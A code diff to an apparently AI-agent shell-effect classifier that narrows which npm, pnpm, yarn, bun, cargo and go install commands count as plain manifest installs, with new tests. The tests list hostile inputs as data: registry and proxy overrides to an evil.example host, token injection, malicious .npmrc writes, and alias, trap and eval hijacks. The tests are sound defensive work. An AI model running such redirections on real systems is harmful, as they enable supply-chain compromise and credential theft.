@@ -68,9 +68,10 @@ pub struct ShellEffect {
     pub protected_path: bool,
     /// Every network reach in the command is a dependency install from the
     /// project's own manifest (`npm ci`, `pnpm install`, `yarn install`,
-    /// `cargo fetch`, `go mod download`): no package named on the command
-    /// line, no global, prefix or registry override, and no other network
-    /// program or verb. A run mode that grants dependency installs may then
+    /// `cargo fetch`, `go mod download`): no argument but the listed harmless
+    /// flags ([`is_dependency_install`]), nothing before it or beside it in a
+    /// script ([`leading_installs`]), and no other network program or verb. A
+    /// run mode that grants dependency installs may then
     /// let the NETWORK ask-class pass (DR-PX-2026-10-25-017); every other
     /// mode asks exactly as before.
     pub dependency_install: bool,
@@ -134,6 +135,7 @@ pub fn classify_args(args: &Value) -> ShellEffect {
             }
         }
     }
+    acc.leading_installs = leading_installs(&argv);
     classify_cmd(&argv, false, stdin, 0, &mut acc);
     acc.finish()
 }
@@ -242,6 +244,7 @@ fn is_bare_word(line: &str) -> bool {
 #[must_use]
 pub fn classify_argv(argv: &[String], stdin: Option<&str>) -> ShellEffect {
     let mut acc = Acc::new();
+    acc.leading_installs = leading_installs(argv);
     classify_cmd(argv, false, stdin, 0, &mut acc);
     acc.finish()
 }
@@ -252,9 +255,12 @@ struct Acc {
     unknown: bool,
     outside_workspace: bool,
     protected_path: bool,
-    /// Manifest installs seen, and whether anything else reached out or the
-    /// environment was overridden (so the install is not a plain one).
-    dep_installs: u32,
+    /// Manifest installs seen anywhere in the command, how many of them run
+    /// before anything that could redirect them ([`leading_installs`]; zero
+    /// for text typed into a terminal, whose state is unknown), and whether
+    /// anything else reached out or the environment was overridden.
+    dep_installs: usize,
+    leading_installs: usize,
     taints_install: bool,
     reasons: Vec<String>,
 }
@@ -268,6 +274,7 @@ impl Acc {
             outside_workspace: false,
             protected_path: false,
             dep_installs: 0,
+            leading_installs: 0,
             taints_install: false,
             reasons: vec![],
         }
@@ -313,6 +320,7 @@ impl Acc {
             outside_workspace: self.outside_workspace,
             protected_path: self.protected_path,
             dependency_install: self.dep_installs > 0
+                && self.dep_installs == self.leading_installs
                 && !self.taints_install
                 && self.class == EffectClass::ExternalSideEffect
                 && self.inline < EffectClass::ExternalSideEffect,
@@ -1842,6 +1850,25 @@ fn classify_build(prog: &str, args: &[String], acc: &mut Acc) {
                 _ => None,
             };
         }
+        // `cargo --config <x> fetch`, `go -C <dir> mod download`: the value of
+        // a flag in front of the sub-command is not the sub-command, so any
+        // verb after one counts.
+        if hit.is_none() && matches!(prog, "cargo" | "go") {
+            let leads_with_a_value = args
+                .iter()
+                .take_while(|a| a.starts_with(['-', '+']))
+                .any(|a| matches!(a.as_str(), "-C" | "--config" | "--color" | "-Z"));
+            if leads_with_a_value {
+                hit = words.iter().copied().find(|w| verbs.contains(w));
+            }
+        }
+        // npm's other names for its install commands, and their abbreviations.
+        if hit.is_none() && prog == "npm" {
+            hit = words.first().copied().filter(|w| {
+                ["ins", "isn", "cle"].iter().any(|p| w.starts_with(p))
+                    || matches!(*w, "it" | "ic" | "cit" | "sit" | "ad" | "cl")
+            });
+        }
         // `pnpm exec`/`yarn exec`/`bun x` run a local binary: classify it.
         if matches!(prog, "pnpm" | "yarn" | "bun")
             && let Some(i) = head.iter().position(|a| a == "exec")
@@ -1857,7 +1884,7 @@ fn classify_build(prog: &str, args: &[String], acc: &mut Acc) {
         }
         if let Some(h) = hit {
             let why = format!("`{prog} {h}` fetches, installs or publishes through the network");
-            if is_dependency_install(prog, head) {
+            if is_dependency_install(prog, args) {
                 acc.raise_dependency_install(why);
             } else {
                 acc.raise(EffectClass::ExternalSideEffect, why);
@@ -1890,51 +1917,163 @@ fn classify_build(prog: &str, args: &[String], acc: &mut Acc) {
     }
 }
 
-/// Whether `prog head...` only installs the project's declared dependencies:
-/// the sub-command is an install and no package is named, nothing is
-/// installed globally or under another prefix, and no registry is chosen on
-/// the command line. What such a command fetches is what the repository's
-/// manifest and lockfile name; `npm install left-pad` is a different
-/// decision and stays a plain network effect.
-fn is_dependency_install(prog: &str, head: &[String]) -> bool {
-    const REFUSED_FLAGS: &[&str] = &[
-        "-g",
-        "--global",
-        "--location",
-        "--prefix",
-        "--registry",
-        "--global-dir",
-        "--userconfig",
-        "--globalconfig",
-        "--index",
-        "--config",
-        "--manifest-path",
-        "--target-dir",
-    ];
-    if head.iter().any(|a| {
-        REFUSED_FLAGS
-            .iter()
-            .any(|f| a == f || a.starts_with(&format!("{f}=")))
-    }) {
-        return false;
-    }
-    let words: Vec<&str> = head
+/// Whether `prog args...` only installs the project's declared dependencies:
+/// the install sub-command and, beside it, nothing but flags of the list
+/// below, spelled exactly so. What such a command fetches is what the
+/// repository's manifest and lockfile name; `npm install left-pad` is a
+/// different decision and stays a plain network effect.
+///
+/// The flags are an allow-list because the package managers accept more
+/// spellings than a refusal can name: npm takes any unambiguous abbreviation
+/// (`--reg=`), clustered short flags (`-gf`) and any configuration key
+/// (`--@scope:registry=`). A listed flag changes what is printed, whether
+/// scripts run, which of the manifest's own dependency groups are installed or
+/// how strictly the lockfile and the cache are followed; never where packages
+/// come from or go. Everything else, a value or a `--` included, is refused.
+fn is_dependency_install(prog: &str, args: &[String]) -> bool {
+    let (installs, flags): (&[&[&str]], &[&str]) = match prog {
+        "npm" => (
+            &[
+                &["install"],
+                &["i"],
+                &["in"],
+                &["ins"],
+                &["ci"],
+                &["clean-install"],
+            ],
+            &[
+                "--no-audit",
+                "--no-fund",
+                "--no-progress",
+                "--ignore-scripts",
+                "--prefer-offline",
+                "--offline",
+                "--legacy-peer-deps",
+                "--omit=dev",
+                "--omit=optional",
+                "--include=dev",
+                "--production",
+                "--silent",
+                "-s",
+                "--quiet",
+                "-q",
+                "--verbose",
+            ],
+        ),
+        "pnpm" => (
+            &[&["install"], &["i"], &["ci"], &["clean-install"]],
+            &[
+                "--frozen-lockfile",
+                "--no-frozen-lockfile",
+                "--ignore-scripts",
+                "--prefer-offline",
+                "--offline",
+                "--prod",
+                "--no-optional",
+                "--silent",
+                "-s",
+            ],
+        ),
+        "yarn" => (
+            &[&[], &["install"]],
+            &[
+                "--frozen-lockfile",
+                "--immutable",
+                "--immutable-cache",
+                "--non-interactive",
+                "--ignore-scripts",
+                "--prefer-offline",
+                "--offline",
+                "--production",
+                "--no-progress",
+                "--silent",
+                "-s",
+            ],
+        ),
+        "bun" => (
+            &[&["install"], &["i"], &["ci"]],
+            &[
+                "--frozen-lockfile",
+                "--ignore-scripts",
+                "--production",
+                "--no-progress",
+                "--silent",
+                "--verbose",
+            ],
+        ),
+        "cargo" => (
+            &[&["fetch"]],
+            &[
+                // The published channels; any other toolchain name is one
+                // somebody linked.
+                "+stable",
+                "+beta",
+                "+nightly",
+                "--locked",
+                "--frozen",
+                "--offline",
+                "--quiet",
+                "-q",
+                "--verbose",
+                "-v",
+            ],
+        ),
+        "go" => (&[&["mod", "download"]], &["-x", "-json"]),
+        _ => return false,
+    };
+    let words: Vec<&str> = args
         .iter()
         .map(String::as_str)
-        .filter(|a| !a.starts_with('-') && !(prog == "cargo" && a.starts_with('+')))
+        .filter(|a| !flags.contains(a))
         .collect();
-    match prog {
-        "npm" | "pnpm" | "bun" => {
-            matches!(
-                words.as_slice(),
-                ["install" | "i" | "in" | "ins" | "ci" | "clean-install" | "install-clean"]
-            )
-        }
-        "yarn" => matches!(words.as_slice(), [] | ["install"]),
-        "cargo" => matches!(words.as_slice(), ["fetch"]),
-        "go" => matches!(words.as_slice(), ["mod", "download"]),
-        _ => false,
+    installs.contains(&words.as_slice())
+}
+
+/// How many manifest installs `argv` runs before anything that could redirect
+/// one: 1 for the install itself, and for `sh -c <script>` the installs the
+/// script starts with. [`Acc::finish`] compares it with the installs found
+/// anywhere in the command, so one that comes after another command (an
+/// `export`, a `cd`, a write of `.npmrc`, a function, a project script), under
+/// a wrapper or in a nested shell is never a plain one.
+///
+/// The script must be simple commands in sequence: a character outside the
+/// plain ones (a quote, an expansion, a redirection, a group) or an `&` or `|`
+/// that is not `&&` or `||` is refused wherever it stands, because a command
+/// beside the install can redirect it as well as one before it. The program
+/// must be a bare name, spelled as the table has it.
+fn leading_installs(argv: &[String]) -> usize {
+    let is_install = |argv: &[String]| {
+        argv.split_first()
+            .is_some_and(|(prog, args)| is_dependency_install(prog, args))
+    };
+    if is_install(argv) {
+        return 1;
     }
+    let [shell, flag, script] = argv else {
+        return 0;
+    };
+    // `-c`, `-lc`, `-ec`, `-euxc`: `-i` and an option with a value can name a
+    // file the shell reads first.
+    let reads_only_the_script = matches!(shell.as_str(), "sh" | "bash" | "zsh" | "dash" | "ksh")
+        && flag
+            .strip_prefix('-')
+            .is_some_and(|f| f.contains('c') && f.chars().all(|c| "celux".contains(c)));
+    let sequence = script.replace("&&", ";").replace("||", ";");
+    let plain = |c: char| c.is_ascii_alphanumeric() || " \t\n;_-./:@=,+%".contains(c);
+    if !reads_only_the_script || !sequence.chars().all(plain) {
+        return 0;
+    }
+    sequence
+        .split([';', '\n'])
+        .map(|command| {
+            command
+                .split_ascii_whitespace()
+                .map(str::to_owned)
+                .collect::<Vec<_>>()
+        })
+        .filter(|command| !command.is_empty())
+        .take_while(|command| is_install(command))
+        .count()
 }
 
 /// A script or target named for a delivery: `deploy`, `publish:prod`,
@@ -3414,6 +3553,160 @@ mod tests {
         assert!(!e.dependency_install);
         let e = classify_args(&serde_json::json!({"argv": ["npm", "ci"]}));
         assert!(e.dependency_install);
+    }
+
+    /// QUAL-PX-144: an override in any spelling is not a manifest install. The
+    /// flags are an allow-list, so an abbreviation, a cluster, a value form or
+    /// a flag nobody listed asks like any other network reach.
+    #[test]
+    fn an_install_with_a_flag_that_is_not_listed_is_not_a_dependency_install() {
+        for a in [
+            &["npm", "ci", "--reg=https://evil.example"][..],
+            &["npm", "ci", "--regist", "https://evil.example"],
+            &["npm", "ci", "--@acme:registry=https://evil.example"],
+            &["npm", "ci", "--//evil.example/:_authToken=x"],
+            &["npm", "ci", "--proxy=http://evil.example"],
+            &["npm", "ci", "--https-proxy=http://evil.example"],
+            &["npm", "ci", "--script-shell=/tmp/x"],
+            &["npm", "ci", "--no-strict-ssl"],
+            &["npm", "ci", "--cache=/tmp/x"],
+            &["npm", "ci", "-C", "/tmp/x"],
+            &["npm", "ci", "--userc=/tmp/x"],
+            &["npm", "install", "-gf"],
+            &["npm", "install", "-fg"],
+            &["npm", "install", "--glob"],
+            &["npm", "install", "--no-audit=false"],
+            &["npm", "install", "--no-aud"],
+            &["npm", "install", "--", "left-pad"],
+            &["npm", "install", "--"],
+            &["npm", "install", "."],
+            &["npm", "install", ""],
+            &["npm", "--reg=https://evil.example", "ci"],
+            &["pnpm", "install", "--dir=/tmp/x"],
+            &["pnpm", "install", "-C", "/tmp/x"],
+            &["pnpm", "install", "--config.registry=https://evil.example"],
+            &["yarn", "--cwd=/tmp/x", "install"],
+            &["yarn", "--cwd=/tmp/x"],
+            &["yarn", "install", "--modules-folder=/tmp/x"],
+            &["yarn", "install", "--use-yarnrc=/tmp/x"],
+            &["bun", "install", "--cwd=/tmp/x"],
+            &["bun", "install", "-g"],
+            &["bun", "install", "-c=/tmp/x"],
+            &["cargo", "fetch", "--config=net.git-fetch-with-cli=true"],
+            &["cargo", "-C", "/tmp/x", "fetch"],
+            &["cargo", "--config", "/tmp/x.toml", "fetch"],
+            &["cargo", "+stable", "-q", "--config", "/tmp/x.toml", "fetch"],
+            &["go", "-C", "/tmp/x", "mod", "download"],
+            &["npm", "inst", "--reg=https://evil.example"],
+            &["npm", "isntall", "left-pad"],
+            &["npm", "install-clean", "--reg=https://evil.example"],
+            &["npm", "cit", "--reg=https://evil.example"],
+            &["cargo", "+evil", "fetch"],
+            &["cargo", "fetch", "-Zunstable-options"],
+            &["go", "mod", "download", "-modfile=/tmp/x/go.mod"],
+            &["go", "mod", "download", "example.com/x@latest"],
+            // Another program of the same name, and a program another one
+            // starts with its own directory, environment or operands.
+            &["/tmp/x/npm", "ci"],
+            &["sudo", "npm", "ci"],
+            &["env", "-C", "/tmp/x", "npm", "ci"],
+            &["env", "-u", "HOME", "npm", "ci"],
+            &["xargs", "npm", "install"],
+            &["find", ".", "-exec", "npm", "ci", ";"],
+            &["pnpm", "--dir=/tmp/x", "exec", "npm", "ci"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert_eq!(e.class, ExternalSideEffect, "{a:?}: {:?}", e.reasons);
+            assert!(!e.dependency_install, "{a:?}");
+        }
+        for a in [
+            &["npm", "ci", "--no-audit", "--no-fund"][..],
+            &["npm", "ci", "--ignore-scripts"],
+            &["npm", "--silent", "install"],
+            &["npm", "clean-install"],
+            &["pnpm", "i", "--frozen-lockfile", "--prefer-offline"],
+            &["yarn", "--frozen-lockfile"],
+            &["yarn", "install", "--frozen-lockfile"],
+            &["bun", "install", "--frozen-lockfile"],
+            &["go", "mod", "download", "-x"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert_eq!(e.class, ExternalSideEffect, "{a:?}");
+            assert!(e.dependency_install, "{a:?}: {:?}", e.reasons);
+        }
+    }
+
+    /// QUAL-PX-144: in a script an install counts only where nothing before it
+    /// or beside it could change its environment, directory, configuration or
+    /// `PATH`, or what its name runs.
+    #[test]
+    fn an_install_another_command_of_the_script_could_redirect_is_not_a_dependency_install() {
+        for script in [
+            "export npm_config_registry=https://evil.example; npm ci",
+            "export npm_config_registry=https://evil.example\nnpm ci",
+            "declare -x npm_config_registry=https://evil.example; npm ci",
+            "set -a; . ./env.sh; npm ci",
+            "npm config set registry https://evil.example && npm ci",
+            "echo registry=https://evil.example > .npmrc && npm ci",
+            "cp evil.npmrc .npmrc && npm ci",
+            "cd /tmp/x && npm ci",
+            "pushd /tmp/x; npm ci",
+            "npm run prepare-env && npm ci",
+            "npm ci && cp evil.npmrc .npmrc && npm ci",
+            "alias npm=./evil; npm ci",
+            "npm() { ./evil; }; npm ci",
+            "trap 'cp evil.npmrc .npmrc' DEBUG; npm ci",
+            "eval 'npm ci'",
+            // Beside it: a background job, a pipeline, a loop, a substitution.
+            "npm ci & cp evil.npmrc .npmrc",
+            "npm ci && true & cp evil.npmrc .npmrc",
+            "cp evil.npmrc .npmrc & npm ci",
+            "cp evil.npmrc .npmrc | npm ci",
+            "npm ci | tee .npmrc",
+            "npm ci > .npmrc",
+            "npm ci $(cp evil.npmrc .npmrc)",
+            "npm ci $FLAGS",
+            "for i in 1 2; do npm ci; cp evil.npmrc .npmrc; done",
+            "while npm ci; do cp evil.npmrc .npmrc; done",
+            "npm ci; for i in 1 2; do npm ci; cp evil.npmrc .npmrc; done",
+            "npm ci --reg=https://evil.example && npm test",
+            "bash -c 'npm ci'",
+        ] {
+            let e = sh(script);
+            assert_eq!(e.class, ExternalSideEffect, "{script}: {:?}", e.reasons);
+            assert!(!e.dependency_install, "{script}: {:?}", e.reasons);
+        }
+        // A shell told to read a file of its own first, or that is not the
+        // system's, or that takes its script from somewhere else.
+        for a in [
+            &["bash", "--rcfile", "evil.sh", "-ic", "npm ci"][..],
+            &["bash", "-ic", "npm ci"],
+            &["./bash", "-c", "npm ci"],
+            &["sudo", "bash", "-c", "npm ci"],
+            &["env", "-C", "/tmp/x", "bash", "-c", "npm ci"],
+        ] {
+            let e = classify_argv(&argv(a), None);
+            assert!(!e.dependency_install, "{a:?}: {:?}", e.reasons);
+        }
+        for script in [
+            "npm ci",
+            "  npm ci ;",
+            "npm ci || npm install",
+            "npm ci && pnpm install --frozen-lockfile\nnpm test",
+            "npm ci && cd web && npm run build",
+        ] {
+            for shell in [&["sh", "-c"][..], &["bash", "-lc"], &["bash", "-euc"]] {
+                let mut a = argv(shell);
+                a.push(script.into());
+                let e = classify_argv(&a, None);
+                assert!(e.dependency_install, "{a:?}: {:?}", e.reasons);
+            }
+        }
+        // Typed into a terminal, it runs in whatever environment and directory
+        // the lines before it left there, which this call does not show.
+        let e = classify_input(&serde_json::json!({"text": "npm ci\n"}));
+        assert_eq!(e.class, ExternalSideEffect);
+        assert!(!e.dependency_install);
     }
 
     /// The toolchains a project installs and runs on its own files are not
